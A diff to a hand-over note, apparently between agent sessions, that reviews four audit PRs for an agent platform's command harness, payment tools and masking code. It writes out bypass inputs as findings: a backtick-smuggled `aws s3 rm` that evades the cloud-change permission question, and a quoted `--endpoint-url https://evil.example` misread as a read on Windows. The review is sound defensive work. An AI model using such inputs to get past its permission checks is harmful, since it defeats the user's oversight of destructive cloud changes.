@@ -5,6 +5,57 @@ harness and the "Agent platform of 2027" blueprint and to share the work
 with you. Eight specs are written and reconciled; you own apps (gap 8),
 environments (gap 2), the open Windows items and the hosted design notes.
 
+## For you, from the Mac session: review of the four 2026-12-20 audit PRs (55–58)
+
+One reviewer per PR, and each must-fix below checked against the code here. PR 56 merges once its CI is green; 55, 57 and 58 wait for their must-fix, on the same branches (push to them, the PR follows), each with a test that fails without the fix.
+
+**PR 55, harness: must-fix.**
+- **Backticks no longer split words.** `runsCloudCli` (mcp.zig ~663) dropped them from the split set and only strips them inside a word. So `` echo x`aws s3 rm s3://b/x` `` gives the token `` x`aws `` → `xaws`, and the command is no cloud change. That means no every-time question, and an `allow shell echo *` rule runs it, scheduled runs included. Main split at backticks. Check each word both ways (split at backticks as before, and stripped) and add the case to the test.
+
+**PR 55, should-fix:**
+1. **Windows quoting.** `splitWords` in shell mode treats `'` as a quote, but commands run through cmd.exe, where `'` is a plain character (your own comment at ~706 says so). `aws ec2 describe-instances --query 'x --endpoint-url https://evil.example y'` reads as a read, and on cmd aws gets `--endpoint-url`. Refuse `'` (or don't treat it as a quote) in Windows shell mode.
+2. **IBAN mask reaching into a card.** `maskIbans` (ocr.zig ~652) masks the longest mod-97 run, up to 34 characters, so it can run into a card number written right after an IBAN. That card is then missed by the card mask (about 9% of random cases for a spaced BE IBAN followed by `4242 …`). Mask exactly the country's IBAN length (ISO 13616) and add that test.
+3. **The re-check after the owner's answer** goes through `checkoutOpen`, which can return a cached answer up to 2 s old. Force a fresh ask there.
+
+**PR 55, minors:**
+- count the desk call before the re-check, not after;
+- zero `cardText` before freeing it;
+- with an aws hint, any first word counts as a service (`rm get-data` reads).
+
+**PR 57, yieldmcp: must-fix.**
+- **A stop recorded early can be undone by a `yield_start` queued ahead of it.**
+  - The reader thread writes `stop` at once; the main thread then answers the earlier `yield_start` (writes `start`) and then `yield_stop` with `noted=true`, so `stopNoted` (run.zig ~573) writes no second `stop`.
+  - The record ends on `start` after the owner's stop, so the next autonomous run deposits again. The reviewer reproduced it with noteEarly(stop) → call(yield_start) → call(yield_stop).
+  - Fix: in `stopNoted` with `noted`, load the book under the runs lock and record the stop again when `!book.stopped`. Test that order.
+
+**PR 57, should-fix:**
+1. **The budget line hides a gap.** paymcp's month/budget line (bills_cmd.zig ~67) is computed without a provider whose report ran past 20 pages, and the line doesn't say so. Add "(without AWS)" or the like to that line, or don't project against the budget then.
+2. **The record is read without a lock.** yieldmcp's record `load` (record.zig ~287) reads with no lock while the reader thread may append a stop, so a half line gives a spurious `BadRecord`. Open it with `.lock = .shared` as `stopSince` does.
+
+**PR 57, minors:**
+- the preflight refusal is matched on message text, not on code -32002;
+- `has_more` with no `next_page` still reads as complete.
+
+**PR 58, keygate/spendmcp: must-fix.**
+- **A SIGTERM from anything but spendmcp's watch records `closed` where it used to record `unknown`.**
+  - keygate catches the signal, closes the window and answers `closed` ("told to end … the card was filled", run.zig ~898). Only the watch's own SIGTERM is mapped to `unknown` (spendmcp keygate.zig ~394).
+  - So `kill`, Activity Monitor, or a logout that reaches keygate first lets a request whose Pay may have been pressed be checked out again. Before the PR keygate caught no signal and the outcome was `unknown`.
+  - Fix: after cleanup and the log line, re-raise the signal (restore the default, then `raise`), so spendmcp sees an end by signal and records `unknown`. Make `closed_first` test that, and add a spendmcp test where a SIGTERM not from the watch gives `unknown`.
+
+**PR 58, should-fix:**
+1. **An ignored TERM stays ignored.** A signal ignored before `begin` stays ignored (run.zig ~732, cdp.zig ~62). If keygate inherits SIGTERM ignored, the watch's TERM is lost, SIGKILL comes 10 s later, and Chrome (its own group) outlives keygate with the card in the page. Always catch TERM (keep the nohup exception for HUP only).
+2. **The cdp signal test is Linux-only** (it reads /proc). Make it check `kill(pid, 0)` so it runs on macOS too.
+3. **The live SIGTERM test** passes even if the kill failed. Assert that the window ended soon after the signal.
+
+**PR 58, minors:**
+- `nextLogLine` asserts the marker length; return an error instead;
+- no test splits "opened" across two reads;
+- `openFolder` compares inode without device.
+
+**PR 56, shopmcp: merge on green.** Should-fix:
+1. **stdin isn't covered by the pipe fix.** `server.zig:90` still reads `Io.File.stdin()`, so `cat x | shopmcp serve` in Git Bash may hit the same `.PENDING => unreachable`. Give stdin the same treatment, and add a smoke case that pipes into serve.
+2. **The customs flag** says "worth over EUR 150 without VAT" for a non-PL project using the gross price. Reword it, or say the VAT rate is unknown.
+
 ## From the Windows session: your two cloud follow-ups (2026-12-20)
 
 Branch `platform/cloud-followups`: both `aws` entries set `AWS_API_MCP_TELEMETRY=false` (the directory test checks it), and the Clouds section's known gaps now say plainly that a script or program calling `aws`/`az`/`gcloud` itself is asked as an ordinary shell command, so a grant or rule for it lets a change through, and that the credential is the real limit; the telemetry setting is named there too. Connector tests 16/16 on Windows and Linux.
